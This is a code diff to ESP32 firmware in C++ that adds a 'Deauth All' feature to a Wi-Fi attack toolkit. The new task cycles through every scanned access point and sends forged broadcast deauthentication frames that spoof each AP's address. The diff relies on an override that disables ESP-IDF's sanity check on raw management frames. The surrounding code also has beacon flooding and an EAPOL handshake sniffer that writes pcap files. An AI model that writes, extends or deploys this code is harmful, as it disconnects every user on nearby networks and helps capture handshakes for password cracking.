@@ -9,14 +9,14 @@
 #include <esp_err.h>
 #include <string.h>
 
-// ================= تجاوز فحص ESP-IDF لإطارات الإدارة (Deauth) =================
+// ================= Bypass ESP-IDF sanity check for Deauth frames =================
 extern "C" int ieee80211_raw_frame_sanity_check(int32_t, int32_t, int32_t) {
     return 0;
 }
 
 namespace {
 
-// ================= 扫描 =================
+// ================= Scan =================
 std::vector<ApInfo> g_aps;
 int g_scanState = 0;  // 0 Idle, 1 Scanning, 2 Done, 3 Failed
 
@@ -26,9 +26,16 @@ uint8_t  g_dBssid[6] = {0};
 uint8_t  g_dDst[6]   = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
 uint8_t  g_dCh       = 1;
 uint32_t g_dSent     = 0;
-uint32_t g_dLimit    = 0;   // 0 = unlimited
+uint32_t g_dLimit    = 0;
 uint16_t g_dDelay    = 20;
 TaskHandle_t g_dTask = nullptr;
+
+// ================= Deauth All =================
+volatile bool g_daRun = false;
+uint32_t g_daSent = 0;
+uint32_t g_daLimit = 0;
+uint16_t g_daDelay = 20;
+TaskHandle_t g_daTask = nullptr;
 
 // ================= Beacon =================
 struct BEnt { uint8_t bssid[6]; String ssid; };
@@ -66,7 +73,6 @@ String macToStr(const uint8_t* m) {
   return String(b);
 }
 
-// Sniffer callback: only memory copy, no file IO (must not block)
 void snifferCb(void* buf, wifi_promiscuous_pkt_type_t type) {
   if (!g_sniffRun) return;
   const wifi_promiscuous_pkt_t* p = (const wifi_promiscuous_pkt_t*)buf;
@@ -156,9 +162,9 @@ void deauthTaskFn(void*) {
     memset(frame, 0, sizeof(frame));
     frame[0] = 0xC0;
     frame[1] = 0x00;
-    memcpy(frame + 4,  g_dDst,   6);   // DA
-    memcpy(frame + 10, g_dBssid, 6);   // SA
-    memcpy(frame + 16, g_dBssid, 6);   // BSSID
+    memcpy(frame + 4,  g_dDst,   6);
+    memcpy(frame + 10, g_dBssid, 6);
+    memcpy(frame + 16, g_dBssid, 6);
     frame[24] = 0x07;
     frame[25] = 0x01;
 
@@ -181,6 +187,54 @@ void deauthTaskFn(void*) {
   }
   g_dRun = false;
   g_dTask = nullptr;
+  vTaskDelete(NULL);
+}
+
+// ================= Deauth All task =================
+void deauthAllTaskFn(void*) {
+  bool logged = false;
+  while (g_daRun) {
+    if (g_aps.empty()) {
+      vTaskDelay(pdMS_TO_TICKS(200));
+      continue;
+    }
+    for (auto& a : g_aps) {
+      if (!g_daRun) break;
+      if (a.channel == 0 || a.channel > 14) continue;
+
+      uint8_t bssid[6];
+      if (!macFromStr(a.bssid, bssid)) continue;
+
+      esp_wifi_set_channel(a.channel, WIFI_SECOND_CHAN_NONE);
+      vTaskDelay(pdMS_TO_TICKS(2));
+
+      uint8_t frame[26];
+      memset(frame, 0, sizeof(frame));
+      frame[0] = 0xC0; frame[1] = 0x00;
+      memset(frame + 4, 0xFF, 6);
+      memcpy(frame + 10, bssid, 6);
+      memcpy(frame + 16, bssid, 6);
+      frame[24] = 0x07; frame[25] = 0x01;
+
+      for (int k = 0; k < 3 && g_daRun; k++) {
+        esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
+        if (err == ESP_OK) {
+          g_daSent++;
+          if (!logged) {
+            logAdd("DeauthAll TX OK (first frame)");
+            logged = true;
+          }
+        } else if (!logged) {
+          logAdd(String("DeauthAll TX err: ") + String((int)err));
+          logged = true;
+        }
+        vTaskDelay(pdMS_TO_TICKS(g_daDelay));
+        if (g_daLimit && g_daSent >= g_daLimit) { g_daRun = false; break; }
+      }
+    }
+  }
+  g_daRun = false;
+  g_daTask = nullptr;
   vTaskDelete(NULL);
 }
 
@@ -321,9 +375,32 @@ void deauthStop() {
 }
 
 bool deauthRunning() { return g_dRun; }
-
 uint32_t deauthSent() { return g_dSent; }
 
+// ---------- Deauth All ----------
+bool deauthAllStart(uint32_t count, uint16_t delayMs) {
+  if (g_daRun) return false;
+  if (g_aps.empty()) return false;
+  g_daLimit = count;
+  g_daSent  = 0;
+  g_daDelay = delayMs ? delayMs : 20;
+  g_daRun   = true;
+  BaseType_t r = xTaskCreatePinnedToCore(deauthAllTaskFn, "deauthAll", 4096, nullptr, 6, &g_daTask, 0);
+  if (r != pdPASS) { g_daRun = false; g_daTask = nullptr; return false; }
+  return true;
+}
+
+void deauthAllStop() {
+  g_daRun = false;
+  uint32_t t0 = millis();
+  while (g_daTask && millis() - t0 < 1500) delay(5);
+  g_daTask = nullptr;
+}
+
+bool deauthAllRunning() { return g_daRun; }
+uint32_t deauthAllSent() { return g_daSent; }
+
+// ---------- Beacon ----------
 bool beaconStart(const std::vector<String>& ssids, uint16_t delayMs) {
   if (g_bRun) return false;
   g_bEnt.clear();
@@ -361,9 +438,9 @@ void beaconStop() {
 }
 
 bool beaconRunning() { return g_bRun; }
-
 uint32_t beaconSent() { return g_bSent; }
 
+// ---------- Sniff ----------
 bool sniffStart(uint8_t channel) {
   if (g_sniffRun) return false;
   g_sCh = channel ? channel : 1;
@@ -392,11 +469,8 @@ void sniffStop() {
 }
 
 bool sniffRunning() { return g_sniffRun; }
-
 uint32_t sniffPackets() { return g_sPkts; }
-
 uint32_t sniffEapol() { return g_sEapol; }
-
 String sniffFile() { return g_pcapPath; }
 
 }  // namespace WifiTools
